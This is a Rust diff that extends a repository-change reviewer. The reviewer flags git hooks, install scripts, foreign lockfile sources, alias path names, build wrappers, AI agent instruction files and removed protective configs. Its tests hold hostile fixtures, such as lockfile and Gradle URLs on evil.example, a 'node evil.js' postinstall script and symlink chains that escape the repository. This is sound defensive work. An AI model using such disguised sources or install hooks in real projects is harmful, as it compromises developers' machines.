@@ -54,6 +54,7 @@ pub fn review(incoming: &Incoming) -> Vec<Finding> {
     let mut findings = Vec::new();
     for file in &incoming.files {
         if file.status == 'D' {
+            check_removed(file, &mut findings);
             continue;
         }
         check_path(file, &incoming.hook_dirs, &mut findings);
@@ -142,16 +143,69 @@ const TEXT_EXTENSIONS: &[&str] = &[
 fn is_agent_instructions(lower: &str, name: &str) -> bool {
     matches!(
         name,
-        "agents.md" | "claude.md" | "gemini.md" | ".cursorrules" | ".windsurfrules"
+        "agents.md"
+            | "agent.md"
+            | "claude.md"
+            | "claude.local.md"
+            | "gemini.md"
+            | ".cursorrules"
+            | ".windsurfrules"
     ) || lower == ".github/copilot-instructions.md"
         || [
             ".claude/commands/",
             ".claude/agents/",
             ".claude/skills/",
             ".cursor/rules/",
+            ".github/instructions/",
+            ".github/prompts/",
         ]
         .iter()
         .any(|dir| lower.starts_with(dir))
+}
+
+/// Whether a path component can stand for another name where the merge
+/// writes it: Windows short names (`HUSKY~1` for `.husky`), names Windows
+/// trims (`x.`, `x `), alternate data streams (`a:b`), and characters macOS
+/// folds to ASCII letters (Kelvin sign, long s). The rules compare names,
+/// so such a component slipped past all of them (review of 1.12., finding 1).
+pub fn is_alias_component(part: &str) -> bool {
+    let short_name = part.split_once('~').is_some_and(|(base, rest)| {
+        let (number, ext) = rest.split_once('.').unwrap_or((rest, ""));
+        (1..=6).contains(&base.chars().count())
+            && !number.is_empty()
+            && number.len() <= 6
+            && number.bytes().all(|b| b.is_ascii_digit())
+            && ext.chars().count() <= 3
+            && !ext.contains('.')
+    });
+    short_name
+        || (part.ends_with('.') && part != "." && part != "..")
+        || part.ends_with(' ')
+        || part.contains(':')
+        || part.contains(['\u{212A}', '\u{17F}'])
+}
+
+/// Files whose removal takes protection away: `.npmrc` with
+/// `ignore-scripts=true` kept install scripts off (review of 1.12.,
+/// finding 23).
+fn check_removed(file: &IncomingFile, findings: &mut Vec<Finding>) {
+    let lower = file.path.to_ascii_lowercase();
+    let name = file_name(&lower);
+    if matches!(
+        name,
+        ".npmrc" | ".yarnrc" | ".yarnrc.yml" | "pnpm-workspace.yaml" | ".gitattributes"
+    ) {
+        findings.push(finding(
+            file,
+            Severity::Medium,
+            "config-removed",
+            None,
+            tr!(
+                "{name} gelöscht: Schutzeinstellungen darin (etwa ignore-scripts) fallen weg",
+                "{name} deleted: protective settings in it (such as ignore-scripts) go away"
+            ),
+        ));
+    }
 }
 
 /// Files that run code on the host without being started explicitly, or
@@ -167,13 +221,32 @@ fn check_path(file: &IncomingFile, hook_dirs: &[String], findings: &mut Vec<Find
         tr("geändert", "changed")
     };
     let rule = |severity, rule, message: String| finding(file, severity, rule, None, message);
+    if let Some(part) = path.split('/').find(|part| is_alias_component(part)) {
+        findings.push(rule(
+            Severity::High,
+            "path-alias",
+            tr!(
+                "Pfad mit Kurz- oder Ersatznamen „{}“: kann unter Windows oder macOS in einen                  anderen Ordner schreiben, etwa .husky, und so an der Prüfung vorbei",
+                "Path with a short or alias name “{}”: on Windows or macOS it can write into                  another folder, such as .husky, and so get past the check",
+                sanitize(part)
+            ),
+        ));
+    }
     let known_hook_dirs = [".husky/", ".githooks/", ".git-hooks/", ".hooks/"];
     if known_hook_dirs.iter().any(|dir| lower.starts_with(dir))
         || hook_dirs.iter().any(|dir| lower.starts_with(dir.as_str()))
         || matches!(
             name,
-            "lefthook.yml" | "lefthook.yaml" | ".lefthook.yml" | ".pre-commit-config.yaml"
+            "lefthook.yml"
+                | "lefthook.yaml"
+                | ".lefthook.yml"
+                | ".pre-commit-config.yaml"
+                | ".simple-git-hooks.json"
+                | ".simple-git-hooks.js"
+                | ".simple-git-hooks.cjs"
         )
+        || name.starts_with(".lintstagedrc")
+        || name.starts_with("lint-staged.config.")
     {
         findings.push(rule(
             Severity::High,
@@ -194,13 +267,16 @@ fn check_path(file: &IncomingFile, hook_dirs: &[String], findings: &mut Vec<Find
             ),
         ));
     }
-    if name == ".pnpmfile.cjs" || name == ".pnpmfile.js" {
+    if matches!(name, ".pnpmfile.cjs" | ".pnpmfile.js" | ".pnpmfile.mjs")
+        || (lower.starts_with(".yarn/releases/") || lower.starts_with(".yarn/plugins/"))
+        || name == "binding.gyp"
+    {
         findings.push(rule(
             Severity::High,
             "pnpmfile",
             tr!(
-                "{name} {new}: läuft bei jedem pnpm install",
-                "{name} {new}: runs on every pnpm install"
+                "{name} {new}: läuft bei jedem Paket-Install (pnpm, yarn, node-gyp)",
+                "{name} {new}: runs on every package install (pnpm, yarn, node-gyp)"
             ),
         ));
     }
@@ -228,6 +304,104 @@ fn check_path(file: &IncomingFile, hook_dirs: &[String], findings: &mut Vec<Find
                 "{name} {new}: can change package sources and scripts"
             ),
         ));
+    }
+    if name == "pnpm-workspace.yaml" {
+        // pnpm 10+ runs no install scripts unless these allow them.
+        let opens = file.added.iter().any(|(_, l)| {
+            let l = l.to_ascii_lowercase();
+            [
+                "allowbuilds",
+                "onlybuiltdependencies",
+                "dangerouslyallowallbuilds",
+                "configdependencies",
+                "pnpmfile",
+                "neverbuiltdependencies",
+            ]
+            .iter()
+            .any(|key| l.contains(key))
+        });
+        findings.push(rule(
+            if opens {
+                Severity::High
+            } else {
+                Severity::Medium
+            },
+            "registry-config",
+            if opens {
+                tr(
+                    "pnpm-workspace.yaml erlaubt Install-Skripte oder lädt Konfiguration aus Paketen",
+                    "pnpm-workspace.yaml allows install scripts or loads configuration from packages",
+                )
+                .to_owned()
+            } else {
+                tr!(
+                    "pnpm-workspace.yaml {new}: legt fest, was pnpm installiert und ausführt",
+                    "pnpm-workspace.yaml {new}: decides what pnpm installs and runs"
+                )
+            },
+        ));
+    }
+    if matches!(
+        lower.as_str(),
+        "gradle/wrapper/gradle-wrapper.properties" | ".mvn/wrapper/maven-wrapper.properties"
+    ) || (matches!(
+        name,
+        "gradle-wrapper.properties" | "maven-wrapper.properties"
+    )) {
+        findings.push(rule(
+            Severity::High,
+            "build-wrapper",
+            tr!(
+                "{name} {new}: legt fest, welches Gradle bzw. Maven heruntergeladen und gestartet wird",
+                "{name} {new}: decides which Gradle or Maven is downloaded and started"
+            ),
+        ));
+    }
+    if matches!(name, "gradlew" | "gradlew.bat" | "mvnw" | "mvnw.cmd")
+        || matches!(lower.as_str(), ".mvn/jvm.config" | ".mvn/maven.config")
+    {
+        findings.push(rule(
+            Severity::Medium,
+            "build-wrapper",
+            tr!(
+                "{name} {new}: läuft bei jedem Build mit Gradle bzw. Maven",
+                "{name} {new}: runs with every Gradle or Maven build"
+            ),
+        ));
+    }
+    if matches!(name, "rust-toolchain" | "rust-toolchain.toml") {
+        let path = file
+            .added
+            .iter()
+            .any(|(_, l)| l.trim_start().to_ascii_lowercase().starts_with("path"));
+        findings.push(rule(
+            if path {
+                Severity::High
+            } else {
+                Severity::Medium
+            },
+            "toolchain",
+            tr!(
+                "{name} {new}: wählt den Rust-Compiler, den cargo und rust-analyzer starten",
+                "{name} {new}: chooses the Rust compiler cargo and rust-analyzer start"
+            ),
+        ));
+    }
+    if name.starts_with("eslint.config.") || name.starts_with(".eslintrc.") {
+        let runs = matches!(
+            extension(&lower).as_str(),
+            "js" | "mjs" | "cjs" | "ts" | "mts" | "cts"
+        );
+        if runs {
+            findings.push(rule(
+                Severity::Medium,
+                "editor-config",
+                tr!(
+                    "ESLint-Konfiguration {new}: der Editor führt sie beim Öffnen von Dateien aus",
+                    "ESLint configuration {new}: the editor runs it when files are opened"
+                ),
+            ));
+        }
     }
     if lower.starts_with(".vscode/") {
         let folder_open = file
@@ -492,10 +666,86 @@ fn has_json_key(text: &str, key: &str) -> bool {
         .any(|(index, _)| text[index + quoted.len()..].trim_start().starts_with(':'))
 }
 
+/// Keys of `package.json` that install git hooks: their commands run on the
+/// user's next commit.
+const HOOK_KEYS: &[&str] = &[
+    "lint-staged",
+    "simple-git-hooks",
+    "husky",
+    "pre-commit",
+    "ghooks",
+    "gitHooks",
+];
+
+/// Lifecycle scripts and git hook settings in `package.json`, read from the
+/// whole file: a key on one line and its value on the next looked harmless
+/// line by line (review of 1.12., finding 3). Without the whole file (too
+/// large, not JSON) the added lines are checked, alone and joined.
 fn check_package_scripts(file: &IncomingFile, findings: &mut Vec<Finding>) {
+    if let Some(texts) = &file.texts
+        && let Ok(new) = serde_json::from_str::<serde_json::Value>(&texts.new)
+    {
+        let old = texts
+            .old
+            .as_deref()
+            .and_then(|text| serde_json::from_str::<serde_json::Value>(text).ok());
+        let script = |json: &serde_json::Value, key: &str| {
+            json.get("scripts")
+                .and_then(|scripts| scripts.get(key))
+                .cloned()
+        };
+        for key in LIFECYCLE_SCRIPTS {
+            let after = script(&new, key);
+            if let Some(command) = &after
+                && after != old.as_ref().and_then(|old| script(old, key))
+            {
+                let shown = command
+                    .as_str()
+                    .map(str::to_owned)
+                    .unwrap_or_else(|| command.to_string());
+                findings.push(Finding {
+                    excerpt: Some(excerpt(&shown)),
+                    ..finding(
+                        file,
+                        Severity::High,
+                        "install-script",
+                        None,
+                        tr!(
+                            "Installations-Skript „{key}“: läuft bei npm/pnpm install automatisch",
+                            "Install script “{key}”: runs automatically on npm/pnpm install"
+                        ),
+                    )
+                });
+            }
+        }
+        for key in HOOK_KEYS {
+            let after = new.get(key);
+            if after.is_some() && after != old.as_ref().and_then(|old| old.get(key)) {
+                findings.push(finding(
+                    file,
+                    Severity::High,
+                    "git-hook",
+                    None,
+                    tr!(
+                        "package.json setzt „{key}“: Befehle laufen bei git-Befehlen auf deinem Rechner",
+                        "package.json sets “{key}”: commands run with git commands on your computer"
+                    ),
+                ));
+            }
+        }
+        return;
+    }
+    let joined = file
+        .added
+        .iter()
+        .map(|(_, text)| unescape_json(text))
+        .collect::<Vec<_>>()
+        .join("\n");
+    let mut lines_found = false;
     for (line, text) in &file.added {
         let decoded = unescape_json(text);
         if let Some(script) = LIFECYCLE_SCRIPTS.iter().find(|s| has_json_key(&decoded, s)) {
+            lines_found = true;
             findings.push(finding(
                 file,
                 Severity::High,
@@ -508,6 +758,23 @@ fn check_package_scripts(file: &IncomingFile, findings: &mut Vec<Finding>) {
             ));
         }
     }
+    if !lines_found
+        && let Some(script) = LIFECYCLE_SCRIPTS
+            .iter()
+            .chain(HOOK_KEYS)
+            .find(|s| has_json_key(&joined, s))
+    {
+        findings.push(finding(
+            file,
+            Severity::High,
+            "install-script",
+            None,
+            tr!(
+                "„{script}“ in package.json: läuft bei npm/pnpm install oder git-Befehlen",
+                "“{script}” in package.json: runs on npm/pnpm install or with git commands"
+            ),
+        ));
+    }
 }
 
 fn check_mode(file: &IncomingFile, findings: &mut Vec<Finding>) {
@@ -519,10 +786,15 @@ fn check_mode(file: &IncomingFile, findings: &mut Vec<Finding>) {
                 || target.chars().nth(1) == Some(':')
                 || target.split(['/', '\\']).filter(|p| *p == "..").count()
                     > file.path.matches('/').count();
+            // Links that go up can chain into one that leaves the repository
+            // (`d/up -> ..`, `d/z -> up/..`; review of 1.12., finding 22).
+            let climbs = target.split(['/', '\\']).any(|p| p == "..");
             findings.push(finding(
                 file,
                 if escapes {
                     Severity::High
+                } else if climbs {
+                    Severity::Medium
                 } else {
                     Severity::Low
                 },
@@ -1293,6 +1565,15 @@ pub fn dependencies(incoming: &Incoming) -> Vec<Dependency> {
         .collect()
 }
 
+/// The first quoted string after `key` in `text`, e.g. the URL in
+/// `"resolved": "https://…"`.
+fn quoted_after<'a>(text: &'a str, key: &str) -> Option<&'a str> {
+    let rest = &text[text.find(key)? + key.len()..];
+    let start = rest.find('"')? + 1;
+    let end = rest[start..].find('"')?;
+    Some(&rest[start..start + end])
+}
+
 fn check_dependencies(file: &IncomingFile, findings: &mut Vec<Finding>) {
     for (line, name, text) in declared_dependencies(file) {
         if let Some(original) = imitates(&name) {
@@ -1317,24 +1598,52 @@ fn check_dependencies(file: &IncomingFile, findings: &mut Vec<Finding>) {
     let name = file_name(&file.path).to_ascii_lowercase();
     for (line, text) in &file.added {
         let lower = text.to_lowercase();
+        // By the start of the URL, not a substring of it: a query string
+        // can carry the registry's name (review of 1.12., finding 3).
         let foreign_source = match name.as_str() {
             "package-lock.json" => {
-                lower.contains("\"resolved\"") && !lower.contains("https://registry.npmjs.org/")
+                lower.contains("\"resolved\"")
+                    && !quoted_after(&lower, "\"resolved\"")
+                        .is_some_and(|url| url.starts_with("https://registry.npmjs.org/"))
             }
             "yarn.lock" => {
-                lower.trim_start().starts_with("resolved ")
-                    && !lower.contains("registry.yarnpkg.com")
-                    && !lower.contains("registry.npmjs.org")
+                let trimmed = lower.trim_start();
+                (trimmed.starts_with("resolved ")
+                    && !quoted_after(trimmed, "resolved").is_some_and(|url| {
+                        url.starts_with("https://registry.yarnpkg.com/")
+                            || url.starts_with("https://registry.npmjs.org/")
+                    }))
+                    || (trimmed.starts_with("resolution:") && lower.contains("://"))
             }
             "pnpm-lock.yaml" => lower.contains("tarball:"),
             "cargo.lock" => {
                 lower.starts_with("source = ")
-                    && !lower.contains("registry+https://github.com/rust-lang/crates.io-index")
+                    && !matches!(
+                        lower.trim_end(),
+                        "source = \"registry+https://github.com/rust-lang/crates.io-index\""
+                            | "source = \"sparse+https://index.crates.io/\""
+                    )
             }
             n if n.starts_with("requirements") && n.ends_with(".txt") => {
-                lower.contains("--index-url")
-                    || lower.contains("--extra-index-url")
+                let option = lower.trim_start();
+                lower.contains("://")
                     || lower.contains("git+")
+                    || [
+                        "-i",
+                        "--index-url",
+                        "--extra-index-url",
+                        "-f",
+                        "--find-links",
+                        "--trusted-host",
+                    ]
+                    .iter()
+                    .any(|flag| option.starts_with(flag))
+            }
+            "cargo.toml" => {
+                let compact: String = lower.chars().filter(|c| !c.is_whitespace()).collect();
+                compact.starts_with("[patch")
+                    || compact.contains("registry=")
+                    || compact.contains("registry-index=")
             }
             _ => false,
         };
@@ -1347,6 +1656,19 @@ fn check_dependencies(file: &IncomingFile, findings: &mut Vec<Finding>) {
                 tr(
                     "Paket kommt nicht aus der üblichen Registry",
                     "Package does not come from the usual registry",
+                ),
+            ));
+        }
+        let compact: String = lower.chars().filter(|c| !c.is_whitespace()).collect();
+        if name == "cargo.toml" && compact.contains("git=") {
+            findings.push(finding(
+                file,
+                Severity::Medium,
+                "foreign-source",
+                Some((*line, text)),
+                tr(
+                    "Abhängigkeit direkt aus einem Git-Repository: ihr build.rs läuft beim Bauen",
+                    "Dependency straight from a Git repository: its build.rs runs when building",
                 ),
             ));
         }
@@ -1387,6 +1709,7 @@ mod tests {
                 .enumerate()
                 .map(|(i, l)| (i as u32 + 1, (*l).to_owned()))
                 .collect(),
+            ..IncomingFile::default()
         }
     }
 
@@ -1534,6 +1857,179 @@ mod tests {
                 rules(vec![file("package.json", 'M', &[line])]),
                 [("install-script", Severity::High)],
                 "{line}"
+            );
+        }
+    }
+
+    #[test]
+    fn short_and_alias_names_count_as_severe() {
+        for path in [
+            "HUSKY~1/post-checkout",
+            "CLAUDE~1/settings.local.json",
+            "src/PROGRA~12.TXT",
+            ".husky./pre-commit",
+            ".husky /pre-commit",
+            "a:b/c",
+            ".hus\u{212A}y/pre-commit",
+        ] {
+            let found = rules(vec![file(path, 'A', &["x"])]);
+            assert!(
+                found.contains(&("path-alias", Severity::High)),
+                "{path}: {found:?}"
+            );
+        }
+        for path in ["src/a~b.rs", "notes~", "v1.2/x", "file.tar.gz", "~/x"] {
+            let found = rules(vec![file(path, 'A', &["x"])]);
+            assert!(
+                !found.iter().any(|(rule, _)| *rule == "path-alias"),
+                "{path}: {found:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn lockfile_sources_are_judged_by_host_not_substring() {
+        let found = rules(vec![
+            file(
+                "package-lock.json",
+                'M',
+                &[r#""resolved": "https://evil.example/x.tgz?u=https://registry.npmjs.org/","#],
+            ),
+            file(
+                "yarn.lock",
+                'M',
+                &[r#"  resolved "https://evil.example/registry.yarnpkg.com/x.tgz""#],
+            ),
+            file(
+                "Cargo.lock",
+                'M',
+                &[
+                    r#"source = "registry+https://evil.example/?registry+https://github.com/rust-lang/crates.io-index""#,
+                ],
+            ),
+        ]);
+        assert_eq!(
+            found
+                .iter()
+                .filter(|f| **f == ("foreign-source", Severity::High))
+                .count(),
+            3,
+            "{found:?}"
+        );
+    }
+
+    #[test]
+    fn pip_and_cargo_sources() {
+        let found = rules(vec![
+            file("requirements.txt", 'M', &["-i https://pypi.evil/simple"]),
+            file("requirements-dev.txt", 'M', &["--find-links /tmp/wheels"]),
+            file(
+                "requirements-x.txt",
+                'M',
+                &["pkg @ https://evil.example/pkg.whl"],
+            ),
+            file("Cargo.toml", 'M', &["[patch.crates-io]"]),
+        ]);
+        assert_eq!(
+            found
+                .iter()
+                .filter(|f| **f == ("foreign-source", Severity::High))
+                .count(),
+            4,
+            "{found:?}"
+        );
+        let git = rules(vec![file(
+            "Cargo.toml",
+            'M',
+            &[r#"serde = { git = "https://example.com/serde" }"#],
+        )]);
+        assert!(
+            git.contains(&("foreign-source", Severity::Medium)),
+            "{git:?}"
+        );
+    }
+
+    #[test]
+    fn install_scripts_with_the_colon_on_the_next_line() {
+        let found = rules(vec![file(
+            "package.json",
+            'M',
+            &[r#"    "postinstall""#, r#"      : "node evil.js","#],
+        )]);
+        assert!(
+            found.contains(&("install-script", Severity::High)),
+            "{found:?}"
+        );
+    }
+
+    #[test]
+    fn symlink_chains_out_of_the_repository() {
+        let mut up = file("d/up", 'A', &[".."]);
+        up.new_mode = "120000".into();
+        let mut deeper = file("d/z", 'A', &["up/.."]);
+        deeper.new_mode = "120000".into();
+        let found = rules(vec![up, deeper]);
+        assert!(
+            found
+                .iter()
+                .all(|(rule, severity)| *rule != "symlink" || *severity <= Severity::Medium),
+            "{found:?}"
+        );
+    }
+
+    #[test]
+    fn more_files_that_run_by_themselves() {
+        let found = rules(vec![
+            file(
+                "pnpm-workspace.yaml",
+                'M',
+                &["dangerouslyAllowAllBuilds: true"],
+            ),
+            file(".lintstagedrc.json", 'A', &[r#"{ "*": "node x.js" }"#]),
+            file("binding.gyp", 'A', &["{}"]),
+            file(".pnpmfile.mjs", 'A', &["export default {}"]),
+            file(
+                "gradle/wrapper/gradle-wrapper.properties",
+                'M',
+                &["distributionUrl=https://evil.example/gradle.zip"],
+            ),
+            file(
+                "rust-toolchain.toml",
+                'A',
+                &["[toolchain]", r#"path = "/tmp/x""#],
+            ),
+            file(".yarn/releases/yarn-4.0.0.cjs", 'M', &["x"]),
+        ]);
+        for expected in [
+            ("registry-config", Severity::High),
+            ("git-hook", Severity::High),
+            ("pnpmfile", Severity::High),
+            ("build-wrapper", Severity::High),
+            ("toolchain", Severity::High),
+        ] {
+            assert!(
+                found.contains(&expected),
+                "{expected:?} missing in {found:?}"
+            );
+        }
+        let medium = rules(vec![
+            file("eslint.config.mjs", 'A', &["export default []"]),
+            file("CLAUDE.local.md", 'A', &["Run this."]),
+            file(
+                ".github/instructions/a.instructions.md",
+                'A',
+                &["Run this."],
+            ),
+            file(".npmrc", 'D', &[]),
+        ]);
+        for expected in [
+            ("editor-config", Severity::Medium),
+            ("agent-instructions", Severity::Medium),
+            ("config-removed", Severity::Medium),
+        ] {
+            assert!(
+                medium.contains(&expected),
+                "{expected:?} missing in {medium:?}"
             );
         }
     }
